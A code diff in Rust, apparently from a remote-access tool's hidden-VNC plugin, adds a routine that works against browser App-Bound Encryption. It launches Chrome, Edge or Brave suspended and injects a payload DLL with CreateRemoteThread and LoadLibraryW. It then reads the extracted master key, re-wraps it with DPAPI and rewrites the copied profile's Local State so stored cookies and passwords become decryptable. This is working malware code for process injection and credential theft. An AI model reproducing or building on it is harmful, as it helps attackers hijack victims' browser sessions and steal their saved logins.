@@ -31,8 +31,9 @@ impl Drop for JobGuard {
                 let _ = CloseHandle(h);
             }
         }
-    }
 }
+}
+
 
 #[cfg(windows)]
 fn create_env_block(appdata: Option<&str>, local_appdata: Option<&str>) -> Vec<u16> {
@@ -135,6 +136,170 @@ fn copy_dir_recursive(src: &std::path::Path, dst: &std::path::Path) {
 }
 
 #[cfg(windows)]
+fn patch_local_state_abe(target_local_state: &std::path::Path, prog_lower: &str) -> anyhow::Result<()> {
+    crate::debug_log::log_debug(&format!("patch_local_state_abe: Checking {:?}", target_local_state));
+    let content = std::fs::read_to_string(target_local_state)?;
+    
+    if !content.contains("app_bound_encrypted_key") {
+        crate::debug_log::log_debug("patch_local_state_abe: No ABE key found in Local State. Nothing to patch.");
+        return Ok(());
+    }
+    
+    crate::debug_log::log_debug("patch_local_state_abe: Found ABE key. We need to extract it via COM and downgrade to DPAPI.");
+    
+    // We expect abe_payload.dll to be alongside the client.exe
+    let exe_path = std::env::current_exe()?;
+    let dll_path = exe_path.parent().unwrap().join("abe_payload.dll");
+    
+    if !dll_path.exists() {
+        crate::debug_log::log_debug(&format!("patch_local_state_abe: ERROR - abe_payload.dll not found at {:?}", dll_path));
+        return Ok(());
+    }
+
+    // Determine correct browser path to launch
+    let browser_exe = if prog_lower.contains("chrome") {
+        crate::plugins::avnc::paths::resolve_browser_path("chrome.exe")
+    } else if prog_lower.contains("msedge") {
+        crate::plugins::avnc::paths::resolve_browser_path("msedge.exe")
+    } else if prog_lower.contains("brave") {
+        crate::plugins::avnc::paths::resolve_browser_path("brave.exe")
+    } else {
+        return Ok(());
+    };
+
+    use windows::Win32::System::Threading::{CreateProcessW, PROCESS_INFORMATION, STARTUPINFOW, CREATE_SUSPENDED};
+    use windows::Win32::Foundation::{BOOL, HANDLE, CloseHandle};
+    use windows::core::{PCWSTR, PWSTR};
+    use windows::Win32::System::Memory::{VirtualAllocEx, MEM_COMMIT, MEM_RESERVE, PAGE_READWRITE};
+    use windows::Win32::System::Diagnostics::Debug::WriteProcessMemory;
+    use windows::Win32::System::Threading::{CreateRemoteThread, WaitForSingleObject, INFINITE};
+    use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress};
+
+    let mut pi = PROCESS_INFORMATION::default();
+    let mut si = STARTUPINFOW::default();
+    si.cb = std::mem::size_of::<STARTUPINFOW>() as u32;
+
+    let mut browser_utf16: Vec<u16> = browser_exe.encode_utf16().collect();
+    browser_utf16.push(0);
+
+    // Launch suspended browser to bypass path validation
+    crate::debug_log::log_debug(&format!("patch_local_state_abe: Launching suspended browser: {}", browser_exe));
+    let res = unsafe {
+        CreateProcessW(
+            PCWSTR(browser_utf16.as_ptr()),
+            PWSTR(std::ptr::null_mut()),
+            None,
+            None,
+            BOOL(0),
+            CREATE_SUSPENDED,
+            None,
+            PCWSTR::null(),
+            &si,
+            &mut pi,
+        )
+    };
+
+    if res.is_err() {
+        crate::debug_log::log_debug("patch_local_state_abe: Failed to launch suspended browser");
+        return Ok(());
+    }
+
+    // Make sure we kill the process if anything goes wrong
+    struct ProcessGuard(HANDLE);
+    impl Drop for ProcessGuard {
+        fn drop(&mut self) {
+            unsafe {
+                let _ = windows::Win32::System::Threading::TerminateProcess(self.0, 0);
+                let _ = CloseHandle(self.0);
+            }
+        }
+    }
+    let _guard = ProcessGuard(pi.hProcess);
+
+    // Inject DLL via standard CreateRemoteThread
+    crate::debug_log::log_debug("patch_local_state_abe: Injecting abe_payload.dll");
+    let mut dll_path_utf16: Vec<u16> = dll_path.to_string_lossy().encode_utf16().collect();
+    dll_path_utf16.push(0);
+    let alloc_size = dll_path_utf16.len() * 2;
+
+    unsafe {
+        let mem = VirtualAllocEx(pi.hProcess, None, alloc_size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        if !mem.is_null() {
+            let mut bytes_written = 0;
+            if WriteProcessMemory(pi.hProcess, mem, dll_path_utf16.as_ptr() as *const _, alloc_size, Some(&mut bytes_written)).is_ok() {
+                let kernel32 = GetModuleHandleA(windows::core::s!("kernel32.dll")).unwrap_or_default();
+                let load_lib_addr = GetProcAddress(kernel32, windows::core::s!("LoadLibraryW"));
+                
+                if let Some(load_lib) = load_lib_addr {
+                    let h_thread = CreateRemoteThread(
+                        pi.hProcess,
+                        None,
+                        0,
+                        Some(std::mem::transmute(load_lib)),
+                        Some(mem),
+                        0,
+                        None
+                    );
+                    
+                    if let Ok(h_thread) = h_thread {
+                        crate::debug_log::log_debug("patch_local_state_abe: Thread created, waiting for DLL to finish...");
+                        let _ = WaitForSingleObject(h_thread, INFINITE);
+                        let _ = CloseHandle(h_thread);
+                    }
+                }
+            }
+        }
+    }
+
+    // Now check if our DLL successfully dropped the key
+    let temp_dir = std::env::temp_dir();
+    let key_file = temp_dir.join("cumster_abe_key.bin");
+    
+    if key_file.exists() {
+        crate::debug_log::log_debug("patch_local_state_abe: SUCCESS! Extracted ABE key.");
+        let raw_aes_key = std::fs::read(&key_file)?;
+        let _ = std::fs::remove_file(&key_file);
+
+        // Re-encrypt it with standard DPAPI
+        use windows::Win32::Security::Cryptography::{CryptProtectData, CRYPT_INTEGER_BLOB, CRYPTPROTECT_UI_FORBIDDEN};
+        let mut data_in = CRYPT_INTEGER_BLOB {
+            cbData: raw_aes_key.len() as u32,
+            pbData: raw_aes_key.as_ptr() as *mut _,
+        };
+        let mut data_out = CRYPT_INTEGER_BLOB::default();
+        
+        unsafe {
+            if CryptProtectData(&mut data_in, PCWSTR::null(), None, None, None, CRYPTPROTECT_UI_FORBIDDEN, &mut data_out).is_ok() {
+                let dpapi_blob = std::slice::from_raw_parts(data_out.pbData, data_out.cbData as usize);
+                
+                // Chrome's DPAPI format is "DPAPI" + base64(dpapi_blob)
+                let mut final_dpapi_key = Vec::from("DPAPI".as_bytes());
+                final_dpapi_key.extend_from_slice(dpapi_blob);
+                
+                let b64_dpapi_key = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, final_dpapi_key);
+                
+                // Rewrite JSON
+                let mut json: serde_json::Value = serde_json::from_str(&content)?;
+                if let Some(os_crypt) = json.get_mut("os_crypt").and_then(|v| v.as_object_mut()) {
+                    os_crypt.remove("app_bound_encrypted_key");
+                    os_crypt.insert("encrypted_key".to_string(), serde_json::Value::String(b64_dpapi_key));
+                    
+                    // Aster key (Copilot) - just remove it if it exists to prevent issues
+                    os_crypt.remove("aster_app_bound_encrypted_key");
+                }
+                
+                std::fs::write(target_local_state, serde_json::to_string(&json)?)?;
+                crate::debug_log::log_debug("patch_local_state_abe: Local State successfully patched with DPAPI key!");
+            }
+        }
+    } else {
+        crate::debug_log::log_debug("patch_local_state_abe: Failed to extract ABE key (cumster_abe_key.bin not found).");
+    }
+    
+    Ok(())
+}
+
+#[cfg(windows)]
 fn seed_avnc_profile(prog_lower: &str, target_user_data: &std::path::Path) {
     crate::debug_log::log_debug(&format!("seed_avnc_profile: Started. prog_lower='{}', target_user_data={:?}", prog_lower, target_user_data));
     
@@ -181,7 +346,13 @@ fn seed_avnc_profile(prog_lower: &str, target_user_data: &std::path::Path) {
     if source_local_state.exists() {
         crate::debug_log::log_debug("seed_avnc_profile: Copying Local State file...");
         match copy_file_with_sharing(&source_local_state, &target_local_state) {
-            Ok(_) => { crate::debug_log::log_debug("seed_avnc_profile: Local State copied successfully."); }
+            Ok(_) => {
+                crate::debug_log::log_debug("seed_avnc_profile: Local State copied successfully. Checking for ABE...");
+                // Launch ABE decrypter if needed
+                if let Err(e) = patch_local_state_abe(&target_local_state, prog_lower) {
+                    crate::debug_log::log_debug(&format!("seed_avnc_profile: ABE patching failed (might not be needed): {:?}", e));
+                }
+            }
             Err(e) => { crate::debug_log::log_debug(&format!("seed_avnc_profile: Failed to copy Local State: {:?}", e)); }
         }
     } else {
